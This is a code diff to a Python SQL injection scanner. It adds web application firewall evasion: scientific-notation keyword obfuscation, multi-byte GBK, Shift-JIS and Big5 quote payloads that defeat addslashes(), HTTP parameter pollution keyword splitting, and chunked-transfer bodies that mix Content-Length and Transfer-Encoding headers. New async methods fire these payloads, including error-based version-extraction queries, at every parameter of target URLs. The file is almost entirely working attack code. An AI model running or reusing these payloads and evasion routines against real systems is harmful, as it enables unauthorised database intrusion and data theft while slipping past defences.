@@ -312,6 +312,13 @@ class SQLiScanner:
         # JSON context
         "{'test': 1}",
         "[1]",
+        # v7.0 B.5: Scientific notation heuristics
+        "-1' or 1.e(1) or '1'='1",
+        "1e0 UNION SELECT NULL-- -",
+        # v7.0 B.7: GBK multi-byte encoding heuristics
+        "%bf%27 OR 1=1-- -",
+        "%A8%27 OR 1=1-- -",
+        "%bf%5c%27 OR 1=1-- -",
     ]
     
     # Time-based payloads
@@ -410,8 +417,24 @@ class SQLiScanner:
             r"(UNION\s+SELECT)",
             lambda m: f"JSON_LENGTH('{{}}') AND {m.group()}",
             p, flags=re.I) if "UNION" in p.upper() else p,
-        # Scientific notation (bypasses AWS WAF signature detection)
+        # ── Scientific notation family (bypasses AWS WAF, F5, generic signature WAFs) ──
+        # Basic: replace spaces with scientific-notation noise
         "scientific_notation": lambda p: p.replace(" ", " 1.e(1) ").replace("=", " 1.e(1) ="),
+        # v7.0 B.5: Keyword-level scientific notation — 1e0UNION, 1e0SELECT
+        "sci_keyword": lambda p: re.sub(
+            r'\b(UNION|SELECT|AND|OR|FROM|WHERE|ORDER|BY|GROUP|HAVING|INSERT|UPDATE|DELETE)\b',
+            lambda m: f'1e0{m.group()}', p, flags=re.I),
+        # v7.0 B.5: Scientific notation in numeric literals — 0e0+UNION, 1337.1337e0+SELECT
+        "sci_numeric_prefix": lambda p: re.sub(
+            r'\b(UNION)\s+(ALL\s+)?(SELECT)\b',
+            lambda m: f'0e0+{m.group(1)} {m.group(2) or ""}{m.group(3)}',
+            p, flags=re.I),
+        # v7.0 B.5: Exponential float spacing — bypass pattern-match on " UNION "
+        "sci_float_space": lambda p: p.replace(" UNION ", " 1.e1UNION ").replace(" SELECT ", " 1.e1SELECT ").replace(" AND ", " 1.e1AND ").replace(" OR ", " 1.e1OR "),
+        # v7.0 B.5: Scientific notation + comment combo
+        "sci_comment_combo": lambda p: re.sub(
+            r'\b(UNION|SELECT)\b',
+            lambda m: f'/*!1e0{m.group()}*/', p, flags=re.I),
         # Vertical tab (%0b) as whitespace
         "vertical_tab": lambda p: p.replace(" ", "%0b"),
         # Form feed (%0c) as whitespace
@@ -420,6 +443,30 @@ class SQLiScanner:
         "crlf_space": lambda p: p.replace(" ", "%0d%0a"),
         # Reverse + concat obfuscation
         "reverse_keyword": lambda p: p.replace("UNION SELECT", "REVERSE('TCELES') REVERSE('NOINU')") if "UNION" in p.upper() else p,
+        # ── v7.0 B.7: GBK / multi-byte encoding bypass ──
+        # When MySQL connection uses GBK/Big5/Shift-JIS charset, %bf%27 becomes a valid
+        # multi-byte char that swallows the backslash from addslashes(), unescaping the quote.
+        # %bf%27 → GBK 2-byte char + literal ' — defeats addslashes() / magic_quotes
+        "gbk_quote": lambda p: p.replace("'", "%bf%27"),
+        # %A8%27 — alternative GBK lead byte (valid 2-byte sequence)
+        "gbk_a8": lambda p: p.replace("'", "%A8%27"),
+        # %bf%5c%27 — explicit 3-byte: GBK lead + backslash + single-quote
+        "gbk_explicit": lambda p: p.replace("'", "%bf%5c%27"),
+        # Shift-JIS variant — %81%27 (valid Shift-JIS lead byte eats the escape)
+        "shiftjis_quote": lambda p: p.replace("'", "%81%27"),
+        # EUC-KR variant — %A1%27 (Korean charset lead byte)
+        "euckr_quote": lambda p: p.replace("'", "%A1%27"),
+        # Big5 variant — %A4%27 (common Big5 lead byte)
+        "big5_quote": lambda p: p.replace("'", "%A4%27"),
+        # Double-encode the GBK pattern for WAFs that URL-decode once
+        "gbk_double_encode": lambda p: p.replace("'", "%25bf%2527"),
+        # ── v7.0 B.3: HTTP Parameter Pollution as evasion ──
+        # Split SQL keywords across duplicate params — backend concatenation reassembles them
+        # This is a payload-level transform: inject &param=rest_of_payload
+        "hpp_union_split": lambda p: p.replace("UNION SELECT", "UNION&=%20SELECT") if "UNION" in p.upper() else p,
+        "hpp_keyword_split": lambda p: re.sub(
+            r'\b(UNION|SELECT|FROM|WHERE|AND|OR)\b',
+            lambda m: m.group()[:2] + '&=' + m.group()[2:], p, flags=re.I) if any(kw in p.upper() for kw in ("UNION", "SELECT", "FROM", "WHERE")) else p,
     }
 
     # ── Smart parameter prioritization ──
@@ -503,6 +550,12 @@ class SQLiScanner:
                 # Scientific notation bypass (AWS WAF specific)
                 lambda p: p.replace(" ", " 1.e(1) "),
                 lambda p: p.replace("UNION", "1.e(UNION)").replace("SELECT", "1.e(SELECT)") if "UNION" in p.upper() else p,
+                # v7.0 B.5: Advanced scientific notation — keyword-level injection
+                lambda p: re.sub(r'\b(UNION|SELECT|AND|OR)\b', lambda m: f'1e0{m.group()}', p, flags=re.I),
+                # v7.0 B.5: Float literal + keyword concat
+                lambda p: re.sub(r'\b(UNION)\s+(SELECT)\b', lambda m: f'0e0+{m.group(1)}/**/0e0+{m.group(2)}', p, flags=re.I),
+                # v7.0 B.5: Exponential notation in WHERE clause
+                lambda p: p.replace("OR 1=1", "OR 1.e0=1.e0").replace("AND 1=1", "AND 1.e0=1.e0"),
             ],
             "techniques": ["time", "boolean"],
         },
@@ -2276,6 +2329,354 @@ class SQLiScanner:
         
         return results
 
+    # ══════════════════════════ MULTI-BYTE (GBK) INJECTION ══════════════════════════
+
+    async def test_multibyte_injection(self, url: str, session: aiohttp.ClientSession,
+                                        waf_name: str = None) -> List[SQLiResult]:
+        """v7.0 B.7: Test multi-byte (GBK/Shift-JIS/Big5) encoding injection.
+
+        When MySQL uses SET NAMES gbk / SET CHARACTER SET gbk, the
+        addslashes() escape (\\') can be defeated by prepending a lead
+        byte that forms a valid 2-byte GBK character with the backslash,
+        leaving the quote unescaped.
+
+        Tests each URL parameter with GBK/Shift-JIS/EUC-KR/Big5 lead-byte
+        payloads and optional charset-manipulation headers.
+        """
+        results = []
+        base, params = self._parse_url(url)
+        if not params:
+            return results
+
+        # Multi-byte payloads: (encoded_payload, display_name, charset_hint)
+        MB_PAYLOADS = [
+            ("%bf%27 OR 1=1-- -", "GBK %bf%27", "gbk"),
+            ("%A8%27 OR 1=1-- -", "GBK %A8%27", "gbk"),
+            ("%bf%5c%27 OR 1=1-- -", "GBK explicit %bf%5c%27", "gbk"),
+            ("%81%27 OR 1=1-- -", "Shift-JIS %81%27", "shift_jis"),
+            ("%A1%27 OR 1=1-- -", "EUC-KR %A1%27", "euc-kr"),
+            ("%A4%27 OR 1=1-- -", "Big5 %A4%27", "big5"),
+            # Error-based extraction variants
+            ("%bf%27 AND EXTRACTVALUE(1,CONCAT(0x7e,version(),0x7e))-- -", "GBK EXTRACTVALUE", "gbk"),
+            ("%bf%27 UNION SELECT NULL-- -", "GBK UNION", "gbk"),
+        ]
+
+        # Baseline (detect pre-existing errors)
+        baseline_body, _ = await self._fetch(url, session)
+        baseline_dbms = self._detect_dbms(baseline_body) if baseline_body else None
+
+        ordered_params = self._prioritize_params(params)
+
+        for param_name in ordered_params:
+            for mb_payload, mb_name, charset in MB_PAYLOADS:
+                test_params = params.copy()
+                original = test_params[param_name][0] if isinstance(test_params[param_name], list) else test_params[param_name]
+                test_params[param_name] = [str(original) + mb_payload]
+                test_url = self._build_url(base, test_params)
+
+                # Try with charset header to coerce server-side charset handling
+                for extra_headers in [
+                    {},  # No extra header — rely on URL-encoded bytes
+                    {"Content-Type": f"text/html; charset={charset}"},
+                    {"Accept-Charset": charset},
+                ]:
+                    try:
+                        headers = {"User-Agent": self.user_agent}
+                        headers.update(extra_headers)
+                        async with self.semaphore:
+                            async with session.get(
+                                test_url, headers=headers,
+                                allow_redirects=True, ssl=False, proxy=self.proxy,
+                                timeout=aiohttp.ClientTimeout(total=self.timeout),
+                            ) as resp:
+                                body = await resp.text(errors="ignore")
+
+                        dbms = self._detect_dbms(body)
+                        if dbms and dbms != baseline_dbms:
+                            extracted = self._extract_error_data(body)
+                            result = SQLiResult(
+                                url=url,
+                                parameter=param_name,
+                                vulnerable=True,
+                                injection_type="error",
+                                dbms=dbms,
+                                technique=f"Multi-byte encoding bypass ({mb_name})",
+                                payload_used=mb_payload,
+                                confidence=0.85,
+                                injection_point="url",
+                                waf_evasion=waf_name or "",
+                            )
+                            if extracted.get("extracted"):
+                                result.db_version = extracted["extracted"]
+                            logger.info(
+                                f"Multi-byte SQLi! {url} param={param_name} "
+                                f"technique={mb_name} dbms={dbms}"
+                            )
+                            results.append(result)
+                            return results  # One finding is enough
+                    except Exception as e:
+                        logger.debug(f"Multi-byte injection error ({mb_name}): {e}")
+                        continue
+
+        return results
+
+    # ══════════════════════════ HPP-ENHANCED SCAN ══════════════════════════
+
+    async def test_hpp_injection(self, url: str, session: aiohttp.ClientSession,
+                                  waf_name: str = None) -> List[SQLiResult]:
+        """v7.0 B.3: HTTP Parameter Pollution as primary evasion vector.
+
+        Instead of only running HPP as a last-resort step, this method applies
+        HPP splitting strategies across ALL parameters during the normal scan flow.
+
+        HPP strategies:
+        1. Duplicate param: ?id=1&id=' OR 1=1-- - (backend concatenates or picks last)
+        2. Split keyword: ?id=' UNI&id=ON SELECT ... (WAF sees fragments, backend joins)
+        3. Array notation: ?id[]=1&id[]=' OR 1=1-- - (PHP array bypass)
+        4. Comma-separated: ?id=1,' OR 1=1-- - (some backends split on comma)
+        """
+        results = []
+        base, params = self._parse_url(url)
+        if not params:
+            return results
+
+        # Baseline
+        baseline_body, _ = await self._fetch(url, session)
+        baseline_dbms = self._detect_dbms(baseline_body) if baseline_body else None
+
+        ordered_params = self._prioritize_params(params)
+
+        # HPP payload templates: list of (display_name, url_builder_func)
+        # Each builder returns a full URL with the HPP manipulation applied
+        hpp_payloads = [
+            "' OR '1'='1",
+            "' UNION SELECT NULL-- -",
+            "' AND EXTRACTVALUE(1,CONCAT(0x7e,version(),0x7e))-- -",
+            "1 OR 1=1-- -",
+        ]
+
+        for param_name in ordered_params:
+            original = params[param_name][0] if isinstance(params[param_name], list) else params[param_name]
+
+            for payload in hpp_payloads:
+                # Apply WAF bypass to the payload if WAF detected
+                test_payload = payload
+                if waf_name:
+                    test_payload = self._apply_waf_bypass(payload, waf_name)[0]
+
+                # Strategy 1: Duplicate param (backend picks last / concatenates)
+                dup_query = urlencode(
+                    {k: (v[0] if isinstance(v, list) else v) for k, v in params.items() if k != param_name}
+                )
+                dup_query += f"&{param_name}={original}&{param_name}={test_payload}"
+                hpp_url_dup = f"{base}?{dup_query}" if dup_query else base
+
+                # Strategy 2: Split SQL keyword across duplicate params
+                split_query = urlencode(
+                    {k: (v[0] if isinstance(v, list) else v) for k, v in params.items() if k != param_name}
+                )
+                if "UNION" in test_payload.upper():
+                    # Split "UNION SELECT" across two params
+                    parts = re.split(r'(?i)(UNION\s+(?:ALL\s+)?SELECT)', test_payload, maxsplit=1)
+                    if len(parts) >= 3:
+                        split_query += f"&{param_name}={original}{parts[0]}UNION&{param_name}= SELECT{parts[2]}"
+                    else:
+                        split_query += f"&{param_name}={original}{test_payload}"
+                else:
+                    split_query += f"&{param_name}={original}{test_payload}"
+                hpp_url_split = f"{base}?{split_query}" if split_query else base
+
+                # Strategy 3: Array notation (PHP picks last element)
+                arr_query = urlencode(
+                    {k: (v[0] if isinstance(v, list) else v) for k, v in params.items() if k != param_name}
+                )
+                arr_query += f"&{param_name}[]={original}&{param_name}[]={test_payload}"
+                hpp_url_arr = f"{base}?{arr_query}" if arr_query else base
+
+                for hpp_url, strategy_name in [
+                    (hpp_url_dup, "duplicate_param"),
+                    (hpp_url_split, "keyword_split"),
+                    (hpp_url_arr, "array_notation"),
+                ]:
+                    try:
+                        body, _ = await self._fetch(hpp_url, session)
+                        if not body:
+                            continue
+                        dbms = self._detect_dbms(body)
+                        if dbms and dbms != baseline_dbms:
+                            extracted = self._extract_error_data(body)
+                            result = SQLiResult(
+                                url=url,
+                                parameter=param_name,
+                                vulnerable=True,
+                                injection_type="error",
+                                dbms=dbms,
+                                technique=f"HPP bypass ({strategy_name})",
+                                payload_used=f"HPP:{strategy_name} {payload}",
+                                confidence=0.80,
+                                injection_point="url",
+                                waf_evasion=waf_name or "",
+                            )
+                            if extracted.get("extracted"):
+                                result.db_version = extracted["extracted"]
+                            logger.info(
+                                f"HPP SQLi! {url} param={param_name} "
+                                f"strategy={strategy_name} dbms={dbms}"
+                            )
+                            results.append(result)
+                            return results  # One HPP finding is enough
+                    except Exception as e:
+                        logger.debug(f"HPP injection error ({strategy_name}): {e}")
+                        continue
+
+        return results
+
+    # ══════════════════════════ CHUNKED TRANSFER INJECTION ══════════════════════════
+
+    async def test_chunked_transfer_injection(self, url: str,
+                                               session: aiohttp.ClientSession,
+                                               waf_name: str = None) -> List[SQLiResult]:
+        """v7.0 B.6: Enhanced chunked transfer encoding WAF bypass.
+
+        Many WAFs don't reassemble chunked HTTP bodies before inspection, or
+        only inspect the first N bytes. This method sends SQLi payloads via
+        chunked POST with multiple strategies:
+
+        1. Variable chunk sizes (tiny 1-3 byte chunks to evade pattern matching)
+        2. Mixed Content-Length + Transfer-Encoding (HTTP smuggling confusion)
+        3. Chunk extensions (;ext=val after chunk size — ignored by servers, confuses WAFs)
+        4. Zero-length chunk padding (0-length chunks interspersed for confusion)
+        """
+        results = []
+        base, params = self._parse_url(url)
+        if not params:
+            return results
+
+        ordered_params = self._prioritize_params(params)
+
+        # Payloads to attempt via chunked encoding
+        chunked_payloads = [
+            ("' OR 1=1-- -", "basic_or"),
+            ("' UNION SELECT NULL-- -", "union_null"),
+            ("' AND EXTRACTVALUE(1,CONCAT(0x7e,version(),0x7e))-- -", "extractvalue"),
+            ("' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(version(),FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -", "floor_rand"),
+        ]
+
+        def _build_chunked_body(body_data: str, strategy: str) -> bytes:
+            """Build raw chunked-encoded body using different strategies."""
+            if strategy == "tiny_chunks":
+                # 1-3 byte chunks — WAF can't pattern-match across chunk boundaries
+                result_bytes = b""
+                i = 0
+                while i < len(body_data):
+                    chunk_sz = random.randint(1, 3)
+                    chunk = body_data[i:i + chunk_sz]
+                    result_bytes += f"{len(chunk):x}\r\n{chunk}\r\n".encode()
+                    i += chunk_sz
+                result_bytes += b"0\r\n\r\n"
+                return result_bytes
+            elif strategy == "chunk_extensions":
+                # Chunk extensions: 5;ext=randomval\r\ndata\r\n — confuses WAF parsers
+                result_bytes = b""
+                chunk_size = max(5, len(body_data) // 3)
+                for i in range(0, len(body_data), chunk_size):
+                    chunk = body_data[i:i + chunk_size]
+                    ext = f";{random.choice(['a', 'ext', 'ver', 'x'])}={random.randint(1, 999)}"
+                    result_bytes += f"{len(chunk):x}{ext}\r\n{chunk}\r\n".encode()
+                result_bytes += b"0\r\n\r\n"
+                return result_bytes
+            elif strategy == "zero_padding":
+                # Intersperse 0-length chunks (valid HTTP, confuses WAFs)
+                result_bytes = b""
+                chunk_size = max(4, len(body_data) // 4)
+                for i in range(0, len(body_data), chunk_size):
+                    chunk = body_data[i:i + chunk_size]
+                    result_bytes += b"0\r\n\r\n"  # Zero-length padding chunk
+                    result_bytes += f"{len(chunk):x}\r\n{chunk}\r\n".encode()
+                result_bytes += b"0\r\n\r\n"
+                return result_bytes
+            else:
+                # Standard: even split into 4 chunks
+                result_bytes = b""
+                chunk_size = max(5, len(body_data) // 4)
+                for i in range(0, len(body_data), chunk_size):
+                    chunk = body_data[i:i + chunk_size]
+                    result_bytes += f"{len(chunk):x}\r\n{chunk}\r\n".encode()
+                result_bytes += b"0\r\n\r\n"
+                return result_bytes
+
+        parsed_url = urlparse(url)
+        post_base = f"{parsed_url.scheme}://{parsed_url.netloc}{parsed_url.path}"
+
+        for param_name in ordered_params[:3]:  # Top 3 params only (expensive technique)
+            original = params[param_name][0] if isinstance(params[param_name], list) else params[param_name]
+
+            for payload, payload_name in chunked_payloads:
+                # Apply WAF bypass to payload content too
+                if waf_name:
+                    payload = self._apply_waf_bypass(payload, waf_name)[0]
+
+                body_data = urlencode({param_name: str(original) + payload})
+
+                for strategy in ["tiny_chunks", "chunk_extensions", "zero_padding", "standard"]:
+                    try:
+                        chunked_body = _build_chunked_body(body_data, strategy)
+
+                        headers_list = [
+                            # Strategy A: Standard chunked
+                            {
+                                "Content-Type": "application/x-www-form-urlencoded",
+                                "Transfer-Encoding": "chunked",
+                                "User-Agent": self.user_agent,
+                            },
+                            # Strategy B: Mixed Content-Length + Transfer-Encoding
+                            # (HTTP smuggling confusion — some WAFs honor CL, backend honors TE)
+                            {
+                                "Content-Type": "application/x-www-form-urlencoded",
+                                "Transfer-Encoding": "chunked",
+                                "Content-Length": str(len(body_data)),
+                                "User-Agent": self.user_agent,
+                            },
+                        ]
+
+                        for hdrs in headers_list:
+                            async with self.semaphore:
+                                async with session.post(
+                                    post_base, data=chunked_body, headers=hdrs,
+                                    allow_redirects=True, ssl=False, proxy=self.proxy,
+                                    timeout=aiohttp.ClientTimeout(total=self.timeout),
+                                ) as resp:
+                                    body = await resp.text(errors="ignore")
+
+                            dbms = self._detect_dbms(body)
+                            if dbms:
+                                extracted = self._extract_error_data(body)
+                                result = SQLiResult(
+                                    url=url,
+                                    parameter=param_name,
+                                    vulnerable=True,
+                                    injection_type="error",
+                                    dbms=dbms,
+                                    technique=f"Chunked transfer bypass ({strategy})",
+                                    payload_used=f"chunked:{strategy} {payload}",
+                                    confidence=0.82,
+                                    injection_point="post",
+                                    waf_evasion=waf_name or "",
+                                )
+                                if extracted.get("extracted"):
+                                    result.db_version = extracted["extracted"]
+                                logger.info(
+                                    f"Chunked transfer SQLi! {url} param={param_name} "
+                                    f"strategy={strategy} dbms={dbms}"
+                                )
+                                results.append(result)
+                                return results  # One finding is enough
+                    except Exception as e:
+                        logger.debug(f"Chunked transfer error ({strategy}): {e}")
+                        continue
+
+        return results
+
     async def test_order_by_injection(self, url: str, param_name: str,
                                        session: aiohttp.ClientSession) -> Optional[SQLiResult]:
         """Test ORDER BY / GROUP BY clause injection.
@@ -2480,75 +2881,31 @@ class SQLiScanner:
                 except Exception as e:
                     logger.debug(f"Second-order SQLi test failed: {e}")
 
-            # ═══ 7. Chunked Transfer WAF Bypass (v3.2) ═══
-            if not results and HAS_ADVANCED and waf_name:
+            # ═══ 7. Multi-byte (GBK/Shift-JIS) Injection (v7.0 B.7) ═══
+            if not results:
                 try:
-                    base_url, params = self._parse_url(url)
-                    if params:
-                        first_param = list(params.keys())[0]
-                        for payload in ["' OR 1=1-- -", "' UNION SELECT NULL-- -"]:
-                            resp = await WAFBypassArsenal.chunked_transfer_bypass(
-                                url, payload, first_param, session, timeout=self.timeout,
-                            )
-                            if resp:
-                                for dbms_name, patterns in self.DBMS_ERRORS.items():
-                                    for pat in patterns:
-                                        if pat.search(resp):
-                                            results.append(SQLiResult(
-                                                url=url,
-                                                parameter=first_param,
-                                                vulnerable=True,
-                                                injection_type="error",
-                                                dbms=dbms_name,
-                                                technique="chunked_transfer_bypass",
-                                                confidence=0.8,
-                                                payload_used=payload,
-                                            ))
-                                            break
-                                    if results:
-                                        break
-                            if results:
-                                break
+                    mb_results = await self.test_multibyte_injection(url, session, waf_name)
+                    results.extend(mb_results)
                 except Exception as e:
-                    logger.debug(f"Chunked transfer bypass failed: {e}")
+                    logger.debug(f"Multi-byte injection test failed: {e}")
 
-            # ═══ 8. HTTP Parameter Pollution (v3.2) ═══
-            if not results and HAS_ADVANCED and waf_name:
+            # ═══ 8. HTTP Parameter Pollution (v7.0 B.3 — promoted from last-resort) ═══
+            if not results:
                 try:
-                    base_url, params = self._parse_url(url)
-                    if params:
-                        first_param = list(params.keys())[0]
-                        for payload in ["' OR '1'='1", "1' AND 1=1-- -"]:
-                            hpp_urls = WAFBypassArsenal.http_parameter_pollution(
-                                url, first_param, payload,
-                            )
-                            for hpp_url in hpp_urls[:2]:
-                                body, _ = await self._fetch(hpp_url, session)
-                                if body:
-                                    for dbms_name, patterns in self.DBMS_ERRORS.items():
-                                        for pat in patterns:
-                                            if pat.search(body):
-                                                results.append(SQLiResult(
-                                                    url=url,
-                                                    parameter=first_param,
-                                                    vulnerable=True,
-                                                    injection_type="error",
-                                                    dbms=dbms_name,
-                                                    technique="hpp_bypass",
-                                                    confidence=0.75,
-                                                    payload_used=payload,
-                                                ))
-                                                break
-                                        if results:
-                                            break
-                                if results:
-                                    break
-                            if results:
-                                break
+                    hpp_results = await self.test_hpp_injection(url, session, waf_name)
+                    results.extend(hpp_results)
                 except Exception as e:
-                    logger.debug(f"HPP bypass failed: {e}")
+                    logger.debug(f"HPP injection test failed: {e}")
 
-            # ═══ 9. Multipart Injection (always as additional vector) ═══
+            # ═══ 9. Chunked Transfer WAF Bypass (v7.0 B.6 — promoted from last-resort) ═══
+            if not results and waf_name:
+                try:
+                    chunked_results = await self.test_chunked_transfer_injection(url, session, waf_name)
+                    results.extend(chunked_results)
+                except Exception as e:
+                    logger.debug(f"Chunked transfer injection test failed: {e}")
+
+            # ═══ 10. Multipart Injection (always as additional vector) ═══
             if not results:
                 try:
                     multipart_results = await self.test_multipart_injection(url, session, waf_name)
@@ -2556,7 +2913,7 @@ class SQLiScanner:
                 except Exception as e:
                     logger.debug(f"Multipart injection test failed: {e}")
 
-            # ═══ 10. Second-Order SQLi (native — when URL matches store patterns) ═══
+            # ═══ 11. Second-Order SQLi (native — when URL matches store patterns) ═══
             if not results:
                 url_path = urlparse(url).path.lower()
                 if self._STORE_PATTERNS.search(url_path):
